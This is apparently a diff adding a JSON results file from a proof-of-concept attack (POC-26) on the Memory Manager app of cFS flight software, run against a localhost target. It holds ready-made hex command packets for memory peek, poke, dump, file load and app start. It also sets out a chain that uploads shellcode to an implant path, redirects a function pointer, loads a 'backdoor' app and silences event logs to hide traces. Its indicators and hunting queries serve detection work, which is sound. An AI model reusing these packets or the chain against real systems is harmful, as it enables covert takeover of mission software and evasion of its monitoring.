@@ -1,0 +1,320 @@
+{
+  "poc_id": "POC-26",
+  "finding_id": "CS-08",
+  "timestamp": "2026-04-28T06:22:05.337092+00:00",
+  "target": "127.0.0.1:1234",
+  "mm_mid": "0x1888",
+  "mode": {
+    "dry_run": false,
+    "aggressive": false,
+    "mem_walk": false
+  },
+  "phase_a": {
+    "mm_pre_registered": false,
+    "probe_results": [
+      {
+        "mid": "0x1888",
+        "log_grew": false,
+        "log_delta": 0,
+        "mm_string_found": false,
+        "likely_active": false
+      },
+      {
+        "mid": "0x188c",
+        "log_grew": false,
+        "log_delta": 0,
+        "mm_string_found": false,
+        "likely_active": false
+      }
+    ],
+    "found_mid": null,
+    "active_mid": "0x1888",
+    "mm_active": false,
+    "evs_pre_size": 1
+  },
+  "phase_b": {
+    "symbols_probed": 8,
+    "results": [
+      {
+        "symbol": "CFE_ES_Global",
+        "offset": 0,
+        "description": "ES 全域狀態結構 — 含 AppTable/TaskTable",
+        "pkt_hex": "1888c0020049098b4346455f45535f476c6f62616c0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 80,
+        "log_delta": 0,
+        "resolved_addr": null
+      },
+      {
+        "symbol": "CFE_ES_TaskData",
+        "offset": 0,
+        "description": "ES 任務資料 — 含 RunStatus/RestartType",
+        "pkt_hex": "1888c003004909bd4346455f45535f5461736b44617461000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 80,
+        "log_delta": 0,
+        "resolved_addr": null
+      },
+      {
+        "symbol": "CFE_EVS_Global",
+        "offset": 0,
+        "description": "EVS 全域 — 含 filter table 指標",
+        "pkt_hex": "1888c004004909dd4346455f4556535f476c6f62616c00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 80,
+        "log_delta": 0,
+        "resolved_addr": null
+      },
+      {
+        "symbol": "CFE_SB_Global",
+        "offset": 0,
+        "description": "SB 全域 — 含 routing table",
+        "pkt_hex": "1888c0050049098c4346455f53425f476c6f62616c0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 80,
+        "log_delta": 0,
+        "resolved_addr": null
+      },
+      {
+        "symbol": "CFE_TBL_TaskData",
+        "offset": 0,
+        "description": "TBL 任務資料 — 含 registry",
+        "pkt_hex": "1888c006004909f14346455f54424c5f5461736b446174610000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 80,
+        "log_delta": 0,
+        "resolved_addr": null
+      },
+      {
+        "symbol": "MM_AppData",
+        "offset": 0,
+        "description": "MM App 狀態 — 含 cmd/err 計數器",
+        "pkt_hex": "1888c007004909d84d4d5f417070446174610000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 80,
+        "log_delta": 0,
+        "resolved_addr": null
+      },
+      {
+        "symbol": "CS_AppData",
+        "offset": 0,
+        "description": "CS App 狀態 — 含 checksum table",
+        "pkt_hex": "1888c008004909c843535f417070446174610000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 80,
+        "log_delta": 0,
+        "resolved_addr": null
+      },
+      {
+        "symbol": "OS_TaskTable",
+        "offset": 0,
+        "description": "OSAL 任務表 — 所有 thread context",
+        "pkt_hex": "1888c009004909c64f535f5461736b5461626c65000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 80,
+        "log_delta": 0,
+        "resolved_addr": null
+      }
+    ]
+  },
+  "phase_c": {
+    "peek_count": 4,
+    "results": [
+      {
+        "address": "0x0",
+        "sym_name": "CFE_ES_Global",
+        "num_bytes": 32,
+        "description": "ES 全域結構頭 32 bytes",
+        "pkt_hex": "1888c00a005102a9080120000000000000000000000000004346455f45535f476c6f62616c000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 88,
+        "log_delta": 0
+      },
+      {
+        "address": "0x0",
+        "sym_name": "CFE_EVS_Global",
+        "num_bytes": 32,
+        "description": "EVS 全域結構頭 32 bytes",
+        "pkt_hex": "1888c00b005102ff080120000000000000000000000000004346455f4556535f476c6f62616c0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 88,
+        "log_delta": 0
+      },
+      {
+        "address": "0x0",
+        "sym_name": "CFE_SB_Global",
+        "num_bytes": 32,
+        "description": "SB 全域結構頭 32 bytes",
+        "pkt_hex": "1888c00c005102ae080120000000000000000000000000004346455f53425f476c6f62616c000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 88,
+        "log_delta": 0
+      },
+      {
+        "address": "0x0",
+        "sym_name": "MM_AppData",
+        "num_bytes": 32,
+        "description": "MM App 自身狀態",
+        "pkt_hex": "1888c00d005102fa080120000000000000000000000000004d4d5f41707044617461000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 88,
+        "log_delta": 0
+      }
+    ]
+  },
+  "phase_d": {
+    "poke_count": 1,
+    "results": [
+      {
+        "address": "0x0",
+        "sym_name": "MM_AppData",
+        "value": "0x0",
+        "data_size": 32,
+        "description": "MM CmdCounter 清零（安全示範）",
+        "safe": true,
+        "pkt_hex": "1888c00e005103f3200100000000000000000000000000004d4d5f41707044617461000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 88,
+        "log_delta": 0
+      }
+    ]
+  },
+  "phase_e": {
+    "dump_count": 3,
+    "results": [
+      {
+        "address": "0x0",
+        "sym_name": "CFE_ES_Global",
+        "num_bytes": 49,
+        "description": "ES 全域結構前 49B (可能含版本/任務名稱)",
+        "pkt_hex": "1888c00f005107bd080131000000000000000000000000004346455f45535f476c6f62616c000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 88,
+        "log_delta": 0,
+        "extracted_event_line": null
+      },
+      {
+        "address": "0x0",
+        "sym_name": "CFE_EVS_Global",
+        "num_bytes": 49,
+        "description": "EVS 全域前 49B",
+        "pkt_hex": "1888c010005107eb080131000000000000000000000000004346455f4556535f476c6f62616c0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 88,
+        "log_delta": 0,
+        "extracted_event_line": null
+      },
+      {
+        "address": "0x31",
+        "sym_name": "CFE_ES_Global",
+        "num_bytes": 49,
+        "description": "ES 全域 offset 49 (第二塊)",
+        "pkt_hex": "1888c0110051078c080131000000000031000000000000004346455f45535f476c6f62616c000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 88,
+        "log_delta": 0,
+        "extracted_event_line": null
+      }
+    ],
+    "max_bytes_per_event": 49,
+    "covert_channel_confirmed": false
+  },
+  "phase_f": {
+    "file_targets": 4,
+    "results": [
+      {
+        "file_path": "/cf/test_payload.bin",
+        "description": "標準 /cf/ 測試檔（安全路徑）",
+        "pkt_hex": "1888c012004105932f63662f746573745f7061796c6f61642e62696e0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 72,
+        "sent": false
+      },
+      {
+        "file_path": "/cf/mm_load_test.bin",
+        "description": "MM 官方測試用路徑",
+        "pkt_hex": "1888c013004105a42f63662f6d6d5f6c6f61645f746573742e62696e0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 72,
+        "sent": false
+      },
+      {
+        "file_path": "/cf/implant.bin",
+        "description": "APT implant 路徑（示範）",
+        "pkt_hex": "1888c014004105d72f63662f696d706c616e742e62696e00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 72,
+        "sent": false
+      },
+      {
+        "file_path": "/tmp/shellcode.bin",
+        "description": "臨時目錄（某些 mission 可寫）",
+        "pkt_hex": "1888c015004105ab2f746d702f7368656c6c636f64652e62696e00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 72,
+        "sent": false
+      }
+    ],
+    "rce_chain": {
+      "step1": "POC-30 CFDP 雙向後門 → 上傳 shellcode 至 /cf/implant.bin",
+      "step2": "MM LOAD_MEM_FROM_FILE /cf/implant.bin → shellcode 複製至目標 RAM 位址",
+      "step3": "MM POKE function_pointer_addr = shellcode_addr → 植入執行路徑",
+      "step4": "觸發條件（timer / command / SCH_LAB scheduled table） → RCE",
+      "step5": "POC-25 EVS Silent + POC-29 CS Bypass → 隱藏所有痕跡",
+      "mitre": "T1059 + T1565.001",
+      "sparta": "EX-0001.01"
+    }
+  },
+  "phase_g": {
+    "cfE_es_cmd_mid": "0x1806",
+    "es_start_app_cc": 4,
+    "scenarios": [
+      {
+        "app_file": "/cf/mm_app.so",
+        "entry_point": "MM_AppMain",
+        "app_name": "MM",
+        "priority": 70,
+        "stack_size": 16384,
+        "description": "標準 MM App 載入",
+        "pkt_hex": "1806c016007104c12f63662f6d6d5f6170702e736f0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000004d4d5f4170704d61696e000000000000000000004d4d0000000000000000000000000000000000004600004000000000",
+        "pkt_len": 120
+      },
+      {
+        "app_file": "/cf/mm_app.elf",
+        "entry_point": "MM_AppMain",
+        "app_name": "MM",
+        "priority": 70,
+        "stack_size": 16384,
+        "description": "ELF 格式（部分 RTOS target）",
+        "pkt_hex": "1806c017007104b22f63662f6d6d5f6170702e656c6600000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000004d4d5f4170704d61696e000000000000000000004d4d0000000000000000000000000000000000004600004000000000",
+        "pkt_len": 120
+      },
+      {
+        "app_file": "/cf/backdoor.so",
+        "entry_point": "BD_Main",
+        "app_name": "BACKDOOR",
+        "priority": 200,
+        "stack_size": 8192,
+        "description": "任意 App 後門載入（APT 終極目標）",
+        "pkt_hex": "1806c018007104562f63662f6261636b646f6f722e736f0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000042445f4d61696e000000000000000000000000004241434b444f4f52000000000000000000000000c800002000000000",
+        "pkt_len": 120
+      }
+    ],
+    "note": "結合 POC-30 CFDP 上傳：攻擊者可在 MM 未部署時動態安裝 MM，達到完整 R/W 原語"
+  },
+  "iocs": {
+    "network": [
+      {
+        "type": "CCSDS UDP",
+        "description": "MM_CMD_MID = 0x1888 UDP dst=1234",
+        "apid_filter": "APID = (0x1888 & 0x07FF) = 0x088",
+        "sigma_rule": "CFS-MM-001"
+      },
+      {
+        "type": "EVS event",
+        "description": "MM_PEEK_INF_EID / MM_POKE_INF_EID in cfe_evs.log",
+        "bypass": "POC-25 DISABLE_APP_EVENT_TYPE MM → IoC 消失"
+      }
+    ],
+    "host": [
+      {
+        "type": "EVS log pattern",
+        "description": "strings cfe_evs.log | grep 'MM Peek\\|MM Poke\\|MM Dump'",
+        "bypass": "POC-25 + CLEAR_LOG → log 抹除"
+      }
+    ],
+    "hunting_queries": [
+      "docker exec <cfs> strings /ram/cfe_evs.log | grep -iE 'mm (peek|poke|dump|fill)'",
+      "tshark -r capture.pcap -Y 'udp.dstport==1234 && (data[0]==0x18 && data[1]==0x88)'",
+      "docker exec <cfs> strings /ram/cfe_evs.log | grep -c 'MM_' | compare baseline"
+    ],
+    "evs_eids": {
+      "MM_PEEK_INF_EID": "每次 PEEK 觸發 — 大量 PEEK = 掃描行為",
+      "MM_POKE_INF_EID": "每次 POKE 觸發",
+      "MM_DUMP_EVENT_INF_EID": "每次 DUMP_IN_EVENT 觸發",
+      "MM_LOAD_FILE_INF_EID": "每次 LOAD_FROM_FILE 觸發 (高危)",
+      "MM_SYM_LOOKUP_INF_EID": "每次 LOOKUP_SYM 觸發"
+    },
+    "evs_silence_bypass": "若攻擊者先執行 POC-25 (EVS Silent Mode)，所有上述 EVS EID 均被屏蔽。唯一剩餘偵測向量：pcap APID 過濾 + 記憶體狀態 diff（需 pre-attack baseline）。"
+  }
+}
